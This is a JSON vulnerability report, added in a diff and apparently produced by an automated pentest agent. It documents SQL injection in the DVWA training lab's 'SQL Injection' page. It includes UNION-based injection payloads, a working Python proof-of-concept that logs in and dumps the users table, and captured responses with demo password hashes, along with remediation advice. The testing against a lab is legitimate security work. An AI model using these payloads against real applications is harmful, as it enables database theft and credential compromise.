@@ -1,0 +1,48 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA \"SQL Injection\" page (`id` parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 07:31:26 UTC",
+    "description": "The **`id`** GET parameter of the DVWA \"SQL Injection\" page (`/vulnerabilities/sqli/`, security level Low) is concatenated unescaped into a MySQL query, allowing an authenticated user to inject arbitrary SQL. A `UNION SELECT` payload dumped the entire **`users`** table, including usernames and MD5 password hashes.",
+    "impact": "Read access to the entire application database from an authenticated session. The PoC returned every row of the `users` table — `user_id`, `first_name`, `last_name`, `user`, and unsalted MD5 `password` hashes (e.g. `admin`, `gordonb`, `1337`) — and enumerated `information_schema`, confirming arbitrary table discovery and extraction. Credential hash disclosure enables offline cracking and potential account takeover across any system sharing those credentials. No data was modified (read-only proof).",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low, the module builds its query by direct string concatenation, equivalent to `SELECT first_name, last_name FROM users WHERE user_id = '$id'` with the raw `id` GET parameter interpolated and no escaping or parameterization. Three independent observations confirm the value reaches the SQL parser: (1) `id=1'` returned a raw MySQL \"syntax error\" message (903-byte response vs. the 4963-byte baseline page), (2) the tautology `id=' OR '1'='1` returned every row of the table instead of one, and (3) `UNION SELECT NULL,NULL -- -` succeeded, matching the query's two-column output and enabling UNION-based extraction. Because the trailing `-- -` comment terminates the original query, the attacker controls the entire SELECT list: `information_schema` queries enumerated the active database, confirmed the table name `users` and its columns (`user_id`, `first_name`, `last_name`, `user`, `password`, `avatar`), and the final payload exfiltrated all rows with concatenated credentials. The application then renders each result row into the HTML response, making the extracted data directly visible.",
+    "poc_description": "1. Log in to DVWA at `/login.php` with the provided credentials and keep the `PHPSESSID` session.\n2. Confirm security level Low via `/security.php`.\n3. Submit the baseline request `GET /vulnerabilities/sqli/?id=1&Submit=Submit` and note the single normal row.\n4. Submit `id=1'` and observe a raw MySQL syntax error, confirming the injection point.\n5. Submit the tautology `id=' OR '1'='1` and observe all user rows returned.\n6. Discover the column count with `id=1' UNION SELECT NULL,NULL -- -` (succeeds — the query selects two columns).\n7. Confirm the active table name via `id=1' UNION SELECT table_name, table_schema FROM information_schema.tables WHERE table_schema=database() -- -` and its columns via `information_schema.columns`.\n8. Dump the users table with `id=1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -` and observe every row, including password hashes, rendered in the response.",
+    "poc_script_code": "```python\nimport requests\n\nBASE = \"http://host.docker.internal:4280\"\n\nsession = requests.Session()\n\n# 1. Log in with the provided lab credentials\nsession.get(f\"{BASE}/login.php\")\nsession.post(\n    f\"{BASE}/login.php\",\n    data={\"username\": \"admin\", \"password\": \"password\", \"Login\": \"Login\"},\n)\n\n# 2. Baseline: normal single-row response\nbaseline = session.get(\n    f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": \"1\", \"Submit\": \"Submit\"}\n)\nprint(\"[baseline]\", baseline.status_code, len(baseline.text))\n\n# 3. Exact payload submitted to the vulnerable `id` parameter\npayload = \"1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -\"\n\nexploit = session.get(\n    f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"}\n)\nprint(\"[exploit]\", exploit.status_code, len(exploit.text))\nprint(exploit.text[exploit.text.find(\"<pre>ID:\"):exploit.text.find(\"</form>\")])\n# Response contains every users-table row, e.g.:\n#   First name: 1 / Surname: admin | admin | admin | 5f4dcc3b5aa765d61d8327deb882cf99\n#   First name: 2 / Surname: Gordon | Brown | gordonb | e99a18c428cb38d5f260853678922e03\n#   First name: 3 / Surname: Hack | Me | 1337 | 8d3533d75ae2c3966d7...\n```",
+    "remediation_steps": "Replace string-concatenated queries with parameterized queries (prepared statements) so user input is never interpreted as SQL — DVWA's own \"Impossible\" security level demonstrates the correct pattern for this module. Additionally, validate that `id` is an integer before use, run the application's database account with least privilege (no schema-wide read access for the web user), suppress raw database errors from responses, and store passwords with a modern salted adaptive hash (bcrypt/argon2) instead of unsalted MD5.",
+    "evidence": "Captured exchanges (Caido proxy, target `host.docker.internal:4280`):\n\n- Request 22 (baseline control) `GET /vulnerabilities/sqli/?id=1&Submit=Submit` → 200, single row (`admin` / `admin`) — normal behavior.\n- Request 23 `id=1'` → 200, 903-byte response showing a raw MySQL syntax error (You have an error in your SQL syntax) — injection point confirmed.\n- Request 24 `id=' OR '1'='1` → 200, all user rows returned (tautology).\n- Request 25 `id=1' UNION SELECT NULL,NULL -- -` → 200, no error — 2-column query confirmed.\n- Requests 26/27 `UNION SELECT ... FROM information_schema.tables/columns WHERE table_schema=database()` → 200, confirmed the active table name **`users`** and its columns (`user_id`, `first_name`, `last_name`, `user`, `password`, `avatar`).\n- Requests 28/29 (final dumps, 200, 6062 bytes) raw response excerpt:\n\n```html\n<pre>ID: 1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -<br />First name: 1<br />Surname: admin | admin | admin | 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n<pre>ID: 1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -<br />First name: 2<br />Surname: Gordon | Brown | gordonb | e99a18c428cb38d5f260853678922e03</pre>\n<pre>ID: 1' UNION SELECT user_id, CONCAT_WS(' | ', first_name, last_name, user, password) FROM users -- -<br />First name: 3<br />Surname: Hack | Me | 1337 | 8d3533d75ae2c3966d7...</pre>\n```\n\nThe MD5 hashes correspond to the seeded demo passwords, and `information_schema` queries in the same chain enumerated the current database's full table and column list, confirming database-wide read access.",
+    "assumptions": "Assumes a valid authenticated DVWA session (module pages require login); the engagement provided `admin` / `password`. Security level confirmed as Low for the tested session.",
+    "counterevidence": "Checked for constraints that could neutralize the finding: the module requires an authenticated session (so unauthenticated exploitation is not demonstrated — reflected in PR:L); the PoC is read-only, so no integrity/availability impact is claimed; the response applies no output encoding or WAF filtering that altered the payload; and no input validation ( addslashes, mysqli_real_escape_string, or prepared statements) is active at Low — the `1'` probe returning a raw MySQL syntax error and the successful UNION enumeration both confirm the value reaches the SQL parser unmodified. The only mitigating context is that this is an isolated training lab with seeded demo data, which bounds real-world business impact but does not affect the technical validity of the injection.",
+    "confidence": "high",
+    "severity_change_conditions": "Demonstrating unauthenticated reachability of the module or write-path impact (e.g. modifying data via the injection) would raise severity; restricting the web application's DB user to least privilege would lower the practical data-exposure scope.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "22",
+      "23",
+      "24",
+      "25",
+      "26",
+      "27",
+      "28",
+      "29"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "e94c5349",
+    "agent_name": "Root Agent"
+  }
+]
